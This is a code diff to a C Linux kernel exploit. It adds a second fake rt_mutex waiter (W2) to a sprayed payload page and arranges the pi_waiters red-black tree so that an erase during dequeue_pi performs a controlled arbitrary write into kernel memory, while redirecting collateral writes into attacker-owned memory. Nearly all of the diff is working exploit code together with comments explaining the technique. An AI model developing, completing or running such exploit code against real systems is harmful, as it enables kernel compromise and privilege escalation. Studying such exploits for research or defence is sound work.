@@ -174,6 +174,8 @@ static struct mm_ctx post_ctx;
 static pid_t child_leak;
 
 uintptr_t page_base;
+static uintptr_t slide_w2_pi;
+static int slide_use_w2;
 uintptr_t fake_lock;
 uintptr_t fake_w0;
 uintptr_t fake_task;
@@ -645,25 +647,40 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
   uint64_t task_group = text_addr(ROOT_TASK_GROUP);
   uint64_t pi_top_task = text_addr(INIT_TASK);
   if (payload_mode == PAGE_PAYLOAD_SLIDE) {
-    write_pc = SLIDE_LOGGERS_0_1;
+    /* W2 anchor: second fake waiter right after W0. Geometry:
+     *   fake_task->pi_waiters  root=leftmost=&W2.pi_tree
+     *   W2.pi_tree  parent_color=1(root) left=&W0.pi_tree right=0 prio=100
+     *   W0.pi_tree  parent=&W2.pi_tree  left=BOOT_ID_DATA  right=0
+     * The [11] dequeue_pi(fake_task, W0) erase then:
+     *   - writes *(BOOT_ID_DATA) = &W2.pi_tree   (the leak marker)
+     *   - __rb_change_child matches W2.rb_left==node -> W2.rb_left=BOOT_ID
+     *     (our page; W2.rb_right stays NULL)
+     *   - leftmost fixup skipped (fake_task leftmost is W2, not W0)
+     * The following enqueue_pi(painted) compares painted(120) vs W2(100):
+     * not-less -> links as W2.rb_right (NULL slot, no descent into the
+     * BOOT_ID "child"). adjust_prio takes leftmost=W2 whose ->task is
+     * INIT_TASK -> rt_mutex_setprio early-bails. Every collateral lands
+     * in our page except the single intended write. */
+    uintptr_t fake_w2 = payload_base + W0_OFF + 0x60;
+    uintptr_t w2_pi = fake_w2 + FAKE_WAITER_PI_TREE_ENTRY_OFF;
+    int parent_fake = 1;
     {
-      /* SLIDE_PARENT=fake: point the W0 pi_tree erase parent at a zeroed
-       * scratch node in our own payload page. Every collateral access the
-       * rb/augment machinery performs on the "parent" (reads at +0x10,
-       * write at +0x08, leftmost fixup walk) then lands in memory we
-       * control instead of kernel .data. The value written to boot_id
-       * becomes our page's kernel address — still a valid kernel pointer
-       * and proof of the arbitrary-write primitive. */
       const char *pm = getenv("SLIDE_PARENT");
-      if (pm && !strcmp(pm, "fake")) {
-        write_pc = payload_base + SCRATCH_OFF + 0x100;
-      }
+      if (pm && !strcmp(pm, "loggers")) parent_fake = 0;
+    }
+    if (parent_fake) {
+      write_pc = w2_pi;
+      slide_use_w2 = 1;
+    } else {
+      write_pc = SLIDE_LOGGERS_0_1;
+      slide_use_w2 = 0;
     }
     write_right = 0;
     write_left = SLIDE_RANDOM_BOOT_ID_DATA;
     waiter_task = SLIDE_INIT_TASK;
     task_group = SLIDE_ROOT_TASK_GROUP;
     pi_top_task = SLIDE_INIT_TASK;
+    slide_w2_pi = w2_pi;
     pr_info("slide payload fake=%s base=%016zx write_pc=%016zx write_left=%016zx waiter_task=%016zx\n",
             slide_fake_noowner() ? "noowner" : "full", (size_t)payload_base,
             (size_t)write_pc, (size_t)write_left, (size_t)waiter_task);
@@ -708,6 +725,21 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     if (payload_mode == PAGE_PAYLOAD_FOPS) {
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF, 0);
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08, 0);
+    } else if (slide_use_w2) {
+      /* fake_task->pi_waiters rooted at W2 (root + leftmost) */
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF, slide_w2_pi);
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08, slide_w2_pi);
+      /* W2 waiter: pi_tree = root marker, left = &W0.pi_tree, right = 0 */
+      put64(p, W0_OFF + 0x60 + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x00, 1);
+      put64(p, W0_OFF + 0x60 + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x08, 0);
+      put64(p, W0_OFF + 0x60 + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x10,
+            fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
+      put32(p, W0_OFF + 0x60 + FAKE_WAITER_TREE_PRIO_OFF, 100);
+      put32(p, W0_OFF + 0x60 + FAKE_WAITER_PI_TREE_PRIO_OFF, 100);
+      put64(p, W0_OFF + 0x60 + FAKE_WAITER_TREE_DEADLINE_OFF, 0);
+      put64(p, W0_OFF + 0x60 + FAKE_WAITER_PI_TREE_DEADLINE_OFF, 0);
+      put64(p, W0_OFF + 0x60 + FAKE_WAITER_TASK_OFF, SLIDE_INIT_TASK);
+      put64(p, W0_OFF + 0x60 + FAKE_WAITER_LOCK_OFF, fake_lock);
     } else {
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF,
             fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
